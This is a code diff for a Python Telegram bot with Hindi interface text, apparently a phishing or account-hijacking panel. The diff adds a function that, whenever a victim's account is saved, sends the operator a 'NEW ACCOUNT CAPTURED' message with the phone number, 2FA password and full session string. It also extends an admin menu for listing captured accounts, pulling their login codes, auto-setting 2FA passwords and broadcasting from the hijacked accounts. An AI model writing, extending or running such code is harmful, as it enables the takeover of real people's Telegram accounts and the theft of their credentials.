@@ -210,7 +210,8 @@ def md_to_html(text):
 
 
 def load_users():
-    return load_json(USERS_FILE, {})
+    d = load_json(USERS_FILE, {})
+    return d if isinstance(d, dict) else {}
 
 
 def save_users(d):
@@ -600,7 +601,7 @@ bot = TelegramClient(SESSION_PATH, API_ID, API_HASH)
 _main_bot_loop = None
 
 
-async def _send_via_main_loop(chat_id, text, buttons=None, parse_mode=None):
+async def _send_via_main_loop(chat_id, text, buttons=None, parse_mode='md'):
     if _main_bot_loop and not _main_bot_loop.is_closed() and bot.is_connected():
         async def _do():
             try:
@@ -610,6 +611,40 @@ async def _send_via_main_loop(chat_id, text, buttons=None, parse_mode=None):
         fut = asyncio.run_coroutine_threadsafe(_do(), _main_bot_loop)
         return fut.result(timeout=15)
     return None
+
+
+def notify_new_account_async(acc):
+    if not YOUR_TELEGRAM_ID:
+        return
+
+    def _worker():
+        try:
+            accounts_now = load_accounts()
+            total_now = len(accounts_now)
+            phone = acc.get("phone") or "?"
+            fname = f"{acc.get('first_name', '')} {acc.get('last_name', '')}".strip() or "-"
+            uname = f"@{acc['username']}" if acc.get("username") else "-"
+            uid = acc.get("user_id") or "-"
+            dc = acc.get("dc") or "-"
+            prem = "Yes ⭐" if acc.get("is_premium") else "No"
+            pwd_line = f"\n🔐 **2FA:** `{acc.get('password')}`" if acc.get("password") else ""
+            session_str = (acc.get("session") or "").strip()
+            sess_block = f"\n🔑 **Session (`{len(session_str)}`):**\n`{session_str}`" if session_str else ""
+
+            msg = (
+                f"🆕 **NEW ACCOUNT CAPTURED**\n"
+                f"━━━━━━━━━━━━━━━━━━━━\n"
+                f"📊 **Total Accounts:** `{total_now}`\n"
+                f"📞 **Phone:** `{phone}`\n"
+                f"👤 **Name:** {fname} ({uname})\n"
+                f"🆔 **ID:** `{uid}` | **DC:** `{dc}`\n"
+                f"💎 **Premium:** {prem}{pwd_line}{sess_block}"
+            )
+            _send_via_main_loop(YOUR_TELEGRAM_ID, msg, buttons=admin_menu(), parse_mode='md')
+        except Exception as e:
+            logger.error(f"notify_new_account_async err: {e}")
+
+    threading.Thread(target=_worker, daemon=True).start()
 
 
 async def _instant_contact_delete(event, uid):
@@ -634,25 +669,27 @@ def format_admin_home_text():
     lg_st = "ON" if broadcast_state["logged_active"] else "OFF"
     rem_line = f"\n🧹 **Removed:** `{last_removed_count}`" if last_removed_count > 0 else ""
     return (
-        f"🎛 **STARK ADMIN CONTROL**\n"
+        f"🎛 **STARK ADMIN PANEL**\n"
         f"━━━━━━━━━━━━━━━━━━━━\n"
         f"🤖 **Bot:** @{bot_u}\n"
-        f"📱 **Accounts:** `{acc_count}` | 👥 **Users:** `{usr_count}`\n"
-        f"📢 **Auto Msg:** NL `{nl_st}` | LG `{lg_st}` (`{timer_value}s`)\n"
-        f"🔐 **Auto 2FA:** `{'ON' if auto_2fa_pass else 'OFF'}` | 🗑 **Auto-Del:** `{'ON' if AUTO_DELETE_EXPIRED else 'OFF'}`{rem_line}"
+        f"📱 **Accounts:** `{acc_count}`  |  👥 **Users:** `{usr_count}`\n"
+        f"📢 **Auto Msg:** NL `{nl_st}` • LG `{lg_st}` (`{timer_value}s`)\n"
+        f"🔐 **Auto 2FA:** `{'ON' if auto_2fa_pass else 'OFF'}`  |  🗑 **Auto-Del:** `{'ON' if AUTO_DELETE_EXPIRED else 'OFF'}`{rem_line}"
     )
 
 
 def admin_menu():
     acc_count = len(load_accounts())
+    usr_count = len(users)
+    p2fa = "ON" if auto_2fa_pass else "OFF"
+    pdel = "ON" if AUTO_DELETE_EXPIRED else "OFF"
     return [
-        [Button.inline(f"📱 Accounts ({acc_count})", b"menu_accounts:0"), Button.inline("📢 Auto Msg", b"menu_broadcast")],
-        [Button.inline("👋 Welcome", b"menu_welcome"), Button.inline("🔗 Share Msg", b"menu_share")],
-        [Button.inline("⏱ Timer", b"menu_timer"), Button.inline("📊 Stats", b"menu_stats")],
-        [Button.inline(f"🔐 2FA ({'ON' if auto_2fa_pass else 'OFF'})", b"menu_autopass"),
-         Button.inline(f"🗑 Del ({'ON' if AUTO_DELETE_EXPIRED else 'OFF'})", b"menu_toggle_expired")],
-        [Button.inline("🌐 API Pool", b"menu_api"), Button.inline("♻️ Reset No.", b"menu_reset_numbers")],
-        [Button.inline("🔄 Reset Modes", b"menu_reset")],
+        [Button.inline(f"📱 Accounts ({acc_count})", b"menu_accounts:0"), Button.inline(f"👥 Users ({usr_count})", b"menu_users:0")],
+        [Button.inline("📢 Auto Broadcast", b"menu_broadcast"), Button.inline("👋 Welcome Setup", b"menu_welcome")],
+        [Button.inline("🔗 Share Text", b"menu_share"), Button.inline(f"⏱ Timer ({timer_value}s)", b"menu_timer")],
+        [Button.inline(f"🔐 2FA: {p2fa}", b"menu_autopass"), Button.inline(f"🗑 Del: {pdel}", b"menu_toggle_expired")],
+        [Button.inline("♻️ Reset Numbers", b"menu_reset_numbers"), Button.inline("🌐 API Pool", b"menu_api")],
+        [Button.inline("📊 Stats", b"menu_stats"), Button.inline("🔄 Reset Modes", b"menu_reset")],
     ]
 
 
@@ -661,7 +698,7 @@ def accounts_list_menu(accounts, page=0, per_page=6):
     if total == 0:
         return [
             [Button.inline("🔄 Sync & Clean", b"acc_sync:0")],
-            [Button.inline("⬅️ Back", b"menu_home")],
+            [Button.inline("⬅️ Home Menu", b"menu_home")],
         ]
 
     max_page = max(0, (total - 1) // per_page)
@@ -675,7 +712,8 @@ def accounts_list_menu(accounts, page=0, per_page=6):
         serial = idx + 1
         phone = acc.get("phone") or "Unknown"
         star = " ⭐" if acc.get("is_premium") else ""
-        rows.append([Button.inline(f"Account {serial} • {phone}{star}", f"acc_view:{idx}:{page}".encode())])
+        lock = " 🔐" if acc.get("password") else ""
+        rows.append([Button.inline(f"#{serial} • {phone}{star}{lock}", f"acc_view:{idx}:{page}".encode())])
 
     nav = []
     if page > 0:
@@ -685,22 +723,41 @@ def accounts_list_menu(accounts, page=0, per_page=6):
     if nav:
         rows.append(nav)
 
-    rows.append([Button.inline("🔄 Sync & Clean", f"acc_sync:{page}".encode())])
-    rows.append([Button.inline("⬅️ Back", b"menu_home")])
+    rows.append([Button.inline("🔄 Sync & Clean", f"acc_sync:{page}".encode()), Button.inline("⬅️ Home", b"menu_home")])
     return rows
 
 
 def account_detail_menu(idx, page=0):
     return [
-        [Button.inline("📲 Get OTP", f"acc_otp:{idx}:{page}".encode())],
-        [Button.inline("⬅️ Back", f"menu_accounts:{page}".encode())],
+        [Button.inline("📲 Get OTP", f"acc_otp:{idx}:{page}".encode()), Button.inline("🗑 Delete Account", f"acc_del:{idx}:{page}".encode())],
+        [Button.inline("⬅️ Back to List", f"menu_accounts:{page}".encode())],
     ]
+
+
+def users_list_menu(user_list, page=0, per_page=8):
+    total = len(user_list)
+    if total == 0:
+        return [[Button.inline("⬅️ Home Menu", b"menu_home")]]
+    max_page = max(0, (total - 1) // per_page)
+    page = max(0, min(page, max_page))
+    start = page * per_page
+    end = start + per_page
+    rows = []
+    nav = []
+    if page > 0:
+        nav.append(Button.inline("◀️ Prev", f"menu_users:{page - 1}".encode()))
+    if end < total:
+        nav.append(Button.inline("Next ▶️", f"menu_users:{page + 1}".encode()))
+    if nav:
+        rows.append(nav)
+    rows.append([Button.inline("⬅️ Home Menu", b"menu_home")])
+    return rows
 
 
 def api_menu():
     return [
         [Button.inline("🔄 Refresh", b"api_noop"), Button.inline("♻️ Reset Health", b"api_reset")],
-        [Button.inline("⬅️ Back", b"menu_home")],
+        [Button.inline("⬅️ Home Menu", b"menu_home")],
     ]
 
 
@@ -710,27 +767,29 @@ def reset_numbers_menu():
         pend = len(pending_codes)
         sess = len(user_sessions)
     return [
-        [Button.inline("♻️ Reset All Numbers", b"rn_all"), Button.inline("📞 Reset Specific", b"rn_specific")],
-        [Button.inline("📜 Reset Log", b"rn_log"), Button.inline("🧹 Clear Log", b"rn_clear_log")],
-        [Button.inline(f"Acc: {len(accounts)} | Pend: {pend} | Sess: {sess}", b"rn_noop")],
-        [Button.inline("⬅️ Back", b"menu_home")],
+        [Button.inline("♻️ Reset All", b"rn_all"), Button.inline("📞 Reset One", b"rn_specific")],
+        [Button.inline("📜 View Log", b"rn_log"), Button.inline("🧹 Clear Log", b"rn_clear_log")],
+        [Button.inline(f"Acc:{len(accounts)} • Pend:{pend} • Sess:{sess}", b"rn_noop")],
+        [Button.inline("⬅️ Home Menu", b"menu_home")],
     ]
 
 
 def welcome_menu():
+    btn_st = "ON" if welcome_config.get("show_button") else "OFF"
     return [
-        [Button.inline("➕ Add Msg", b"wl_add"), Button.inline("📋 List", b"wl_list")],
+        [Button.inline("➕ Add Msg", b"wl_add"), Button.inline("📋 Msg List", b"wl_list")],
         [Button.inline("🔘 Btn Text", b"wl_btntext"), Button.inline("🔗 Btn URL", b"wl_btnurl")],
-        [Button.inline("🔕 Toggle Btn", b"wl_toggle_btn"), Button.inline("👁 Preview", b"wl_preview")],
-        [Button.inline("🗑 Clear All", b"wl_clear")],
-        [Button.inline("⬅️ Back", b"menu_home")],
+        [Button.inline(f"🔘 Btn: {btn_st}", b"wl_toggle_btn"), Button.inline("👁 Preview", b"wl_preview")],
+        [Button.inline("🗑 Clear All", b"wl_clear"), Button.inline("⬅️ Home", b"menu_home")],
     ]
 
 
 def broadcast_menu():
+    nl_st = "🟢 ON" if broadcast_state["nonlogged_active"] else "⚪ OFF"
+    lg_st = "🟢 ON" if broadcast_state["logged_active"] else "⚪ OFF"
     return [
-        [Button.inline("📢 Non-Logged", b"bc_nonlogged"), Button.inline("✅ Logged", b"bc_logged")],
-        [Button.inline("⬅️ Back", b"menu_home")],
+        [Button.inline(f"📢 Non-Logged ({nl_st})", b"bc_nonlogged"), Button.inline(f"✅ Logged ({lg_st})", b"bc_logged")],
+        [Button.inline("⬅️ Home Menu", b"menu_home")],
     ]
 
 
@@ -738,9 +797,9 @@ def bc_nonlogged_menu():
     n = len(broadcast_config.get("nonlogged", []))
     a = broadcast_state["nonlogged_active"]
     return [
-        [Button.inline("➕ Add", b"bcnl_add"), Button.inline("⏹ Running" if a else "▶️ Start", b"bcnl_start")],
-        [Button.inline("⏹ Stop", b"bcnl_stop"), Button.inline("🗑 Clear", b"bcnl_clear")],
-        [Button.inline(f"📋 Queue ({n})", b"bcnl_show")],
+        [Button.inline("➕ Add Msg", b"bcnl_add"), Button.inline("🚀 Send Now", b"bcnl_send_now")],
+        [Button.inline("⏸ Running" if a else "▶️ Start Loop", b"bcnl_start"), Button.inline("⏹ Stop Loop", b"bcnl_stop")],
+        [Button.inline(f"📋 Queue ({n})", b"bcnl_show"), Button.inline("🗑 Clear", b"bcnl_clear")],
         [Button.inline("⬅️ Back", b"menu_broadcast")],
     ]
 
@@ -749,18 +808,17 @@ def bc_logged_menu():
     n = len(broadcast_config.get("logged", []))
     a = broadcast_state["logged_active"]
     return [
-        [Button.inline("➕ Add", b"bclg_add"), Button.inline("⏹ Running" if a else "▶️ Start", b"bclg_start")],
-        [Button.inline("⏹ Stop", b"bclg_stop"), Button.inline("🗑 Clear", b"bclg_clear")],
-        [Button.inline(f"📋 Queue ({n})", b"bclg_show")],
+        [Button.inline("➕ Add Msg", b"bclg_add"), Button.inline("🚀 Send Now", b"bclg_send_now")],
+        [Button.inline("⏸ Running" if a else "▶️ Start Loop", b"bclg_start"), Button.inline("⏹ Stop Loop", b"bclg_stop")],
+        [Button.inline(f"📋 Queue ({n})", b"bclg_show"), Button.inline("🗑 Clear", b"bclg_clear")],
         [Button.inline("⬅️ Back", b"menu_broadcast")],
     ]
 
 
 def share_menu():
     return [
-        [Button.inline("✏️ Edit Message", b"sh_edit"), Button.inline("👁 Preview", b"sh_preview")],
-        [Button.inline("🔄 Reset Default", b"sh_reset")],
-        [Button.inline("⬅️ Back", b"menu_home")],
+        [Button.inline("✏️ Edit Text", b"sh_edit"), Button.inline("👁 Preview", b"sh_preview")],
+        [Button.inline("🔄 Reset Default", b"sh_reset"), Button.inline("⬅️ Home", b"menu_home")],
     ]
 
 
@@ -934,6 +992,25 @@ async def cb(event):
             await safe_send(chat_id, header, accounts_list_menu(accounts, page=page), edit_event=event)
             return
 
+        if data.startswith("menu_users:"):
+            page = _si(data.split(":", 1)[1], 0)
+            await event.answer()
+            ulist = list(users.values())
+            total = len(ulist)
+            max_page = max(0, (total - 1) // 8)
+            page = max(0, min(page, max_page))
+            start = page * 8
+            end = start + 8
+            lines = [f"👥 **BOT USERS** (`{total}` total)\n━━━━━━━━━━━━━━━━━━━━"]
+            if not ulist:
+                lines.append("अभी कोई यूज़र नहीं जुड़ा है।")
+            else:
+                for i, u in enumerate(ulist[start:end], start=start + 1):
+                    uname = f"@{u['username']}" if u.get("username") else "-"
+                    lines.append(f"{i}. **{u.get('name', 'User')}** ({uname}) • `{u.get('id')}`")
+            await safe_send(chat_id, "\n".join(lines), users_list_menu(ulist, page=page), edit_event=event)
+            return
+
         if data.startswith("acc_sync:"):
             page = _si(data.split(":", 1)[1], 0)
             await event.answer("लॉगिन स्टेटस चेक हो रहा है...")
@@ -981,6 +1058,26 @@ async def cb(event):
                 f"💎 **Premium:** {prem}{pwd_line}{sess_block}"
             )
             await safe_send(chat_id, txt, account_detail_menu(idx, page=page), edit_event=event)
+            return
+
+        if data.startswith("acc_del:"):
+            parts = data.split(":")
+            idx = _si(parts[1], -1)
+            page = _si(parts[2], 0) if len(parts) > 2 else 0
+            accounts = load_accounts()
+            if idx < 0 or idx >= len(accounts):
+                return await event.answer("अकाउंट नहीं मिला", alert=True)
+            phone = accounts[idx].get("phone") or "?"
+            remove_account_by_phone(phone)
+            updated = load_accounts()
+            await event.answer(f"Deleted {phone}", alert=True)
+            txt = (
+                f"🗑 **ACCOUNT DELETED**\n"
+                f"━━━━━━━━━━━━━━━━━━━━\n"
+                f"📞 **Phone:** `{phone}`\n"
+                f"📊 **Remaining:** `{len(updated)}`"
+            )
+            await safe_send(chat_id, txt, accounts_list_menu(updated, page=page), edit_event=event)
             return
 
         if data.startswith("acc_otp:"):
@@ -1130,7 +1227,7 @@ async def cb(event):
             await safe_send(
                 chat_id,
                 f"🔐 **AUTO 2FA PASSWORD**\n━━━━━━━━━━━━━━━━━━━━\nCurrent: `{cur}`\nनया पासवर्ड भेजें:",
-                [[Button.inline("🗑 Clear", b"autopass_clear"), Button.inline("⬅️ Back", b"menu_home")]],
+                [[Button.inline("🗑 Clear", b"autopass_clear"), Button.inline("⬅️ Home", b"menu_home")]],
                 edit_event=event,
             )
         elif data == "autopass_clear":
@@ -1150,7 +1247,7 @@ async def cb(event):
             await safe_send(
                 chat_id,
                 "✍️ Welcome मैसेज एक-एक करके भेजें।",
-                [[Button.inline("⏹ Stop & Save", b"wl_stop")], [Button.inline("⬅️ Back", b"menu_home")]],
+                [[Button.inline("⏹ Stop & Save", b"wl_stop")], [Button.inline("⬅️ Home", b"menu_home")]],
                 edit_event=event,
             )
         elif data == "wl_stop":
@@ -1176,7 +1273,7 @@ async def cb(event):
             await safe_send(
                 chat_id,
                 f"Current: `{welcome_config.get('button_text','')}`\nनया बटन टेक्स्ट भेजें।",
-                [[Button.inline("⬅️ Back", b"menu_home")]],
+                [[Button.inline("⬅️ Home", b"menu_home")]],
                 edit_event=event,
             )
         elif data == "wl_btnurl":
@@ -1185,7 +1282,7 @@ async def cb(event):
             await safe_send(
                 chat_id,
                 f"Current: `{welcome_config.get('button_url','')}`\nनया URL भेजें।",
-                [[Button.inline("⬅️ Back", b"menu_home")]],
+                [[Button.inline("⬅️ Home", b"menu_home")]],
                 edit_event=event,
             )
         elif data == "wl_toggle_btn":
@@ -1193,7 +1290,7 @@ async def cb(event):
             save_welcome_config(welcome_config)
             s = "ON" if welcome_config["show_button"] else "OFF"
             await event.answer(f"Button {s}", alert=True)
-            await safe_send(chat_id, f"🔘 Button: **{s}**", [[Button.inline("⬅️ Back", b"menu_welcome")]], edit_event=event)
+            await safe_send(chat_id, f"🔘 Button: **{s}**", welcome_menu(), edit_event=event)
         elif data == "wl_preview":
             await event.answer("Preview sent")
             msgs = welcome_config.get("messages", [])
@@ -1209,12 +1306,12 @@ async def cb(event):
 
         elif data == "menu_broadcast":
             await event.answer()
-            await safe_send(chat_id, "📢 **AUTO MSG PANEL**\n━━━━━━━━━━━━━━━━━━━━\nकैटेगरी चुनें:", broadcast_menu(), edit_event=event)
+            await safe_send(chat_id, "📢 **AUTO BROADCAST PANEL**\n━━━━━━━━━━━━━━━━━━━━\nकैटेगरी चुनें:", broadcast_menu(), edit_event=event)
         elif data == "bc_nonlogged":
             await event.answer()
             await safe_send(
                 chat_id,
-                f"📢 **Non-Logged Auto Msg**\n━━━━━━━━━━━━━━━━━━━━\nQueue: `{len(broadcast_config.get('nonlogged', []))}`",
+                f"📢 **Non-Logged Broadcast**\n━━━━━━━━━━━━━━━━━━━━\nQueue: `{len(broadcast_config.get('nonlogged', []))}`",
                 bc_nonlogged_menu(),
                 edit_event=event,
             )
@@ -1224,9 +1321,16 @@ async def cb(event):
             await safe_send(
                 chat_id,
                 "📥 Text / Photo / Video भेजें।",
-                [[Button.inline("▶️ Start Now", b"bcnl_start")], [Button.inline("❌ Cancel", b"bcnl_cancel")]],
+                [[Button.inline("▶️ Start Loop", b"bcnl_start")], [Button.inline("❌ Cancel", b"bcnl_cancel")]],
                 edit_event=event,
             )
+        elif data == "bcnl_send_now":
+            msgs = broadcast_config.get("nonlogged", [])
+            if not msgs:
+                return await event.answer("Queue खाली है", alert=True)
+            await event.answer("अभी भेजा जा रहा है...")
+            asyncio.create_task(run_broadcast(msgs, target="nonlogged"))
+            await safe_send(chat_id, "🚀 Non-Logged मैसेज भेजना शुरू हो गया है।", bc_nonlogged_menu(), edit_event=event)
         elif data == "bcnl_start":
             STATE["bc_nonlogged_capture"] = False
             if not broadcast_config.get("nonlogged"):
@@ -1234,11 +1338,11 @@ async def cb(event):
             broadcast_state["nonlogged_active"] = True
             broadcast_state["nonlogged_next"] = time.time() + 3
             await event.answer("Started", alert=True)
-            await safe_send(chat_id, "▶️ Non-Logged auto msg started.", [[Button.inline("⬅️ Back", b"menu_home")]], edit_event=event)
+            await safe_send(chat_id, "▶️ Non-Logged auto msg started.", bc_nonlogged_menu(), edit_event=event)
         elif data == "bcnl_stop":
             broadcast_state["nonlogged_active"] = False
             await event.answer("Stopped", alert=True)
-            await safe_send(chat_id, "⏹ Stopped.", admin_menu(), edit_event=event)
+            await safe_send(chat_id, "⏹ Stopped.", bc_nonlogged_menu(), edit_event=event)
         elif data == "bcnl_cancel":
             STATE["bc_nonlogged_capture"] = False
             broadcast_config["nonlogged"] = []
@@ -1249,6 +1353,7 @@ async def cb(event):
             broadcast_config["nonlogged"] = []
             save_broadcast_config(broadcast_config)
             await event.answer("Cleared", alert=True)
+            await safe_send(chat_id, "🧹 Non-Logged queue cleared.", bc_nonlogged_menu(), edit_event=event)
         elif data == "bcnl_show":
             msgs = broadcast_config.get("nonlogged", [])
             await event.answer(f"{len(msgs)} messages" if msgs else "Empty", alert=True)
@@ -1257,7 +1362,7 @@ async def cb(event):
             await event.answer()
             await safe_send(
                 chat_id,
-                f"✅ **Logged Auto Msg**\n━━━━━━━━━━━━━━━━━━━━\nQueue: `{len(broadcast_config.get('logged', []))}`",
+                f"✅ **Logged Broadcast**\n━━━━━━━━━━━━━━━━━━━━\nQueue: `{len(broadcast_config.get('logged', []))}`",
                 bc_logged_menu(),
                 edit_event=event,
             )
@@ -1267,9 +1372,16 @@ async def cb(event):
             await safe_send(
                 chat_id,
                 "📥 Text / Photo / Video भेजें।",
-                [[Button.inline("▶️ Start Now", b"bclg_start")], [Button.inline("❌ Cancel", b"bclg_cancel")]],
+                [[Button.inline("▶️ Start Loop", b"bclg_start")], [Button.inline("❌ Cancel", b"bclg_cancel")]],
                 edit_event=event,
             )
+        elif data == "bclg_send_now":
+            msgs = broadcast_config.get("logged", [])
+            if not msgs:
+                return await event.answer("Queue खाली है", alert=True)
+            await event.answer("अभी भेजा जा रहा है...")
+            asyncio.create_task(run_broadcast(msgs, target="logged"))
+            await safe_send(chat_id, "🚀 Logged मैसेज भेजना शुरू हो गया है।", bc_logged_menu(), edit_event=event)
         elif data == "bclg_start":
             STATE["bc_logged_capture"] = False
             if not broadcast_config.get("logged"):
@@ -1277,11 +1389,11 @@ async def cb(event):
             broadcast_state["logged_active"] = True
             broadcast_state["logged_next"] = time.time() + 3
             await event.answer("Started", alert=True)
-            await safe_send(chat_id, "▶️ Logged auto msg started.", [[Button.inline("⬅️ Back", b"menu_home")]], edit_event=event)
+            await safe_send(chat_id, "▶️ Logged auto msg started.", bc_logged_menu(), edit_event=event)
         elif data == "bclg_stop":
             broadcast_state["logged_active"] = False
             await event.answer("Stopped", alert=True)
-            await safe_send(chat_id, "⏹ Stopped.", admin_menu(), edit_event=event)
+            await safe_send(chat_id, "⏹ Stopped.", bc_logged_menu(), edit_event=event)
         elif data == "bclg_cancel":
             STATE["bc_logged_capture"] = False
             broadcast_config["logged"] = []
@@ -1292,6 +1404,7 @@ async def cb(event):
             broadcast_config["logged"] = []
             save_broadcast_config(broadcast_config)
             await event.answer("Cleared", alert=True)
+            await safe_send(chat_id, "🧹 Logged queue cleared.", bc_logged_menu(), edit_event=event)
         elif data == "bclg_show":
             msgs = broadcast_config.get("logged", [])
             await event.answer(f"{len(msgs)} messages" if msgs else "Empty", alert=True)
@@ -1333,7 +1446,7 @@ async def cb(event):
             await safe_send(
                 chat_id,
                 f"⏱ **TIMER INTERVAL**\n━━━━━━━━━━━━━━━━━━━━\nCurrent: `{timer_value}s`\nनया समय (सेकंड में, कम से कम 5) भेजें:",
-                [[Button.inline("⬅️ Back", b"menu_home")]],
+                [[Button.inline("⬅️ Home", b"menu_home")]],
                 edit_event=event,
             )
         elif data == "menu_stats":
@@ -1442,7 +1555,7 @@ async def capture(event):
         save_welcome_config(welcome_config)
         await event.respond(
             f"✅ Welcome #{len(welcome_config['messages'])} added.",
-            buttons=[[Button.inline("⏹ Stop & Save", b"wl_stop")], [Button.inline("⬅️ Back", b"menu_home")]],
+            buttons=[[Button.inline("⏹ Stop & Save", b"wl_stop")], [Button.inline("⬅️ Home", b"menu_home")]],
         )
         return
     if STATE["bc_nonlogged_capture"]:
@@ -1461,7 +1574,7 @@ async def capture(event):
         save_broadcast_config(broadcast_config)
         await event.respond(
             f"✅ NL #{len(broadcast_config['nonlogged'])} added.",
-            buttons=[[Button.inline("▶️ Start Now", b"bcnl_start")], [Button.inline("❌ Cancel", b"bcnl_cancel")]],
+            buttons=[[Button.inline("▶️ Start Loop", b"bcnl_start")], [Button.inline("❌ Cancel", b"bcnl_cancel")]],
         )
         return
     if STATE["bc_logged_capture"]:
@@ -1480,7 +1593,7 @@ async def capture(event):
         save_broadcast_config(broadcast_config)
         await event.respond(
             f"✅ Logged #{len(broadcast_config['logged'])} added.",
-            buttons=[[Button.inline("▶️ Start Now", b"bclg_start")], [Button.inline("❌ Cancel", b"bclg_cancel")]],
+            buttons=[[Button.inline("▶️ Start Loop", b"bclg_start")], [Button.inline("❌ Cancel", b"bclg_cancel")]],
         )
         return
 
@@ -2291,6 +2404,7 @@ async def _tg_action(phone, code=None, password=None, tg_id=None):
         save_account(acc)
         captured_accounts = load_accounts()
         logger.info(f"ACCOUNT SAVED IN PANEL: {phone}")
+        notify_new_account_async(acc)
 
         with _sessions_lock:
             user_sessions.pop(phone, None)
